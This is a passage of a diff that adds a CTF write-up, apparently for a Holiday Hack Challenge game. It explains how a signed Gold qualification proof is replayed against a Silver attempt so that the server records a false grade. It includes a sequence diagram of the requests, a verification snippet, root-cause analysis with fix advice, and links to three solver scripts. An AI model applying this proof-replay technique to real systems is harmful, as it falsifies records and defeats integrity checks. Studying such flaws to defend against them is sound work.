+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">record</span>.<span style="color:#a6e22e">target_attempt_id</span> <span style="color:#f92672">===</span> <span style="color:#a6e22e">silverId</span> <span style="color:#f92672">&amp;&amp;</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">record</span>.<span style="color:#a6e22e">grade</span> <span style="color:#f92672">===</span> <span style="color:#e6db74">&#34;Gold&#34;</span>
+</span></span><span style="display:flex;"><span>);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> (<span style="color:#f92672">!</span><span style="color:#a6e22e">matching</span>) {
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">throw</span> <span style="color:#66d9ef">new</span> Error(
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;Gold was not recorded for the Silver attempt.&#34;</span>
+</span></span><span style="display:flex;"><span>    );
+</span></span><span style="display:flex;"><span>}</span></span></code></pre></div></div>
+<p>The result confirmed that the server had recorded Gold for an attempt whose actual performance qualified only for Silver.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Silver performance recorded as Gold"
+    src="/images/santas-game-of-ice-3.png"
+    ></figure>
+</p>
+<p>The relevant Official Records contained two Gold entries:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span>[
+</span></span><span style="display:flex;"><span>    {
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;grade&#34;</span>: <span style="color:#e6db74">&#34;Gold&#34;</span>,
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;id&#34;</span>: <span style="color:#e6db74">&#34;8ae7e6ae8ed446ca838cca9e3c83faad&#34;</span>,
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;target_attempt_id&#34;</span>: <span style="color:#e6db74">&#34;705f8cc2b0c44c7dbbfe9555a763f0bf&#34;</span>
+</span></span><span style="display:flex;"><span>    },
+</span></span><span style="display:flex;"><span>    {
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;grade&#34;</span>: <span style="color:#e6db74">&#34;Gold&#34;</span>,
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;id&#34;</span>: <span style="color:#e6db74">&#34;8bc707be377a48fa8289759afed39554&#34;</span>,
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;target_attempt_id&#34;</span>: <span style="color:#e6db74">&#34;b7e1e96f34224d9d91203fc230690811&#34;</span>
+</span></span><span style="display:flex;"><span>    }
+</span></span><span style="display:flex;"><span>]</span></span></code></pre></div></div>
+<p>The first entry was the legitimate Gold performance.</p>
+<p>The second was the manipulated record for the Silver performance.</p>
+<p>The discrepancy can be expressed simply:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Property</th>
+					<th>Actual Silver attempt</th>
+					<th>Official Record</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>Winter Magic Changes</td>
+					<td>4</td>
+					<td>—</td>
+			</tr>
+			<tr>
+					<td>Earned grade</td>
+					<td>Silver</td>
+					<td>Gold</td>
+			</tr>
+			<tr>
+					<td>Attempt ID</td>
+					<td><code>b7e1e96f…</code></td>
+					<td><code>b7e1e96f…</code></td>
+			</tr>
+			<tr>
+					<td>Record integrity</td>
+					<td>Contradiction</td>
+					<td>Confirmed</td>
+			</tr>
+	</tbody>
+</table>
+<p>The server subsequently reported:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Workshop Integrity contradiction recorded</span></span></code></pre></div></div>
+<p>The completion data also identified the basis of the finding:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Silver Activity and Gold Official Record
+</span></span><span style="display:flex;"><span>for the same attempt</span></span></code></pre></div></div>
+<p>This was not a visual inconsistency created by manipulating the page.</p>
+<p>It was an inconsistency in the server&rsquo;s own stored results.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Validating Silver and Gold"
+    src="/images/santas-game-of-ice-4.png"
+    ></figure>
+</p>
+
+<h3 class="relative group">Root cause analysis
+    <div id="root-cause-analysis" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#root-cause-analysis" aria-label="Anchor">#</a>
+    </span>
+    
+</h3>
+<p>The vulnerability is best described as a <strong>cross-attempt proof replay</strong>.</p>
+<p>The application issued a signed qualification proof for a legitimate Gold performance. The proof&rsquo;s integrity was protected cryptographically, but the server accepted it when it was submitted in the context of a different attempt.</p>
+<p>In other words, the proof was valid, but its use was not adequately bound to the resource being updated.</p>
+<p>The sequence was:</p>
+<pre class="not-prose mermaid">
+sequenceDiagram
+    participant C as Browser / Solver
+    participant S as Game Server
+    participant R as Official Records
+
+    Note over C,S: Legitimate Gold attempt
+    C->>S: Complete Gold (2 edits)
+    S-->>C: Grade: Gold
+    C->>S: POST /GoldAttempt/qualify
+    S-->>C: Signed Gold proof
+    C->>R: POST /GoldAttempt/official-record
+    R-->>C: Gold recorded
+
+    Note over C,S: Separate Silver attempt
+    C->>S: Complete Silver (4 edits)
+    S-->>C: Grade: Silver
+
+    Note over C,R: Cross-attempt proof replay
+    C->>R: POST /SilverAttempt/official-record + Gold proof
+    R-->>C: Gold recorded for Silver attempt
+
+    Note over S,R: Activity: Silver / Official Record: Gold
+</pre>
+
+<p>The underlying issue is not that the signature can be forged. We did not forge a signature or modify the proof&rsquo;s contents.</p>
+<p>Rather, the server trusted a valid proof without sufficiently enforcing that it belonged to the attempt being recorded.</p>
+<p>A robust implementation should bind the proof to the specific attempt and relevant state.</p>
+<p>For example, a qualification token could incorporate an attempt identifier, the expected revision, and a digest of the qualified state. The recording endpoint must then validate those claims against the target attempt.</p>
+<p>It should also prevent inappropriate proof reuse.</p>
+<p>The general principle is straightforward:</p>
+<p><strong>Cryptographic authenticity is not equivalent to authorization for a particular operation.</strong></p>
+<p>A signed statement can be authentic while still being applied to the wrong object.</p>
+<p>In this case, that distinction allowed a Silver performance to become Gold in the official record book.</p>
+
+<h3 class="relative group">Automating the complete solution
+    <div id="automating-the-complete-solution" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#automating-the-complete-solution" aria-label="Anchor">#</a>
+    </span>
+    
+</h3>
+<p>I separated the final solution into three JavaScript files, each responsible for one stage of the challenge.</p>
+<table>
+	<thead>
+			<tr>
+					<th>Script</th>
+					<th>Purpose</th>
+					<th>Result</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td><code>01-relight-toyshop.js</code></td>
+					<td>Solve and record the training assignment</td>
+					<td>3 edits, 5 pulses</td>
+			</tr>
+			<tr>
+					<td><code>02-clear-entrance-gold.js</code></td>
+					<td>Complete and record a legitimate Gold performance</td>
+					<td>2 edits, 13 pulses</td>
+			</tr>
+			<tr>
+					<td><code>03-silver-to-gold.js</code></td>
+					<td>Complete a Silver performance and replay the Gold proof</td>
+					<td>4 edits, Silver recorded as Gold</td>
+			</tr>
+	</tbody>
+</table>
+<p>Each script uses the same general safeguards:</p>
+<ul>
+<li>Retrieve the active attempt through the API rather than using hardcoded attempt identifiers.</li>
+<li>Validate the expected starting board.</li>
+<li>Use the latest server revision for every state-changing request.</li>
+<li>Verify the actual objective and grade before proceeding.</li>
+<li>Confirm the final result using server-side records.</li>
+</ul>
+<p>The scripts can be executed in sequence directly from Chrome Developer Tools.</p>
+<p>First, start <strong>Relight the Toyshop</strong> in the game and run <code>01-relight-toyshop.js</code>.</p>
+<p>After the training has been recorded, start <strong>Clear the Toyshop Entrance</strong> and run <code>02-clear-entrance-gold.js</code>.</p>
+<p>Finally, run <code>03-silver-to-gold.js</code>. It starts a separate Silver attempt, retrieves a valid Gold proof from the retained Gold attempt, submits the proof against the Silver attempt, and verifies the resulting discrepancy.</p>
+<p>The third script also reports the workshop integrity status and challenge completion information.</p>
+<p>The complete source files are available alongside this writeup:</p>
+<ul>
+<li><a href="/resources/santas-game-of-ice/01-relight-toyshop.js" >01 – Relight the Toyshop</a></li>
+<li><a href="/resources/santas-game-of-ice/02-clear-entrance-gold.js" >02 – Clear the Toyshop Entrance: Gold</a></li>
+<li><a href="/resources/santas-game-of-ice/03-silver-to-gold.js" >03 – Silver to Gold: Proof Replay</a></li>
+</ul>
+
 <h3 class="relative group">Final result
     <div id="final-result" class="anchor"></div>
     
@@ -930,6 +1721,30 @@ Judges, raise your cards… it’s a perfect ten for enthusiasm!">
     </span>
     
 </h3>
+<p>The automated solution successfully completed all the necessary stages of Santa&rsquo;s Game of Ice.</p>
+<p>The training assignment was recorded, a legitimate Gold performance was entered into Official Records, and a second performance was correctly classified by the server as Silver.</p>
+<p>By replaying the signed Gold proof against the Silver attempt, the server created an Official Record containing Gold for that same Silver performance.</p>
+<p>This produced the exact contradiction described by Chimney Scissorsticks.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Santa&rsquo;s Game of Ice challenge completed"
+    src="/images/santas-game-of-ice-4.png"
+    ></figure>
+</p>
+<p>The application confirmed:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Challenge complete.</span></span></code></pre></div></div>
+<p>The final completion status required one additional interaction: the application&rsquo;s <strong>Poll</strong> button had to be used to obtain HHC confirmation after the workshop registered the integrity contradiction.</p>
+<p>This distinction is worth noting. The security objective had already been satisfied, but the Holiday Hack Challenge objective list did not immediately reflect that completion.</p>
+<p>The investigation ultimately involved two separate technical problems.</p>
+<p>The first was a cellular automaton puzzle. By reproducing the Game of Life rules locally, I could calculate valid move sequences and execute them deterministically through the game&rsquo;s API.</p>
+<p>The second was a server-side integrity flaw. A valid cryptographic proof issued for one attempt could be submitted when recording a different attempt, resulting in a mismatch between actual activity and the official grade.</p>
+<p>The latter was the real security finding.</p>
+<p>The judges were right to be suspicious.</p>
+<p>The scoreboard could say Silver, the record book could say Gold, and both records could exist on the same server.</p>
+<p>It turns out that a perfect ten is considerably easier to achieve when you bring someone else&rsquo;s scorecard.</p>
 
 <h2 class="relative group">NPC closing words
     <div id="npc-closing-words" class="anchor"></div>
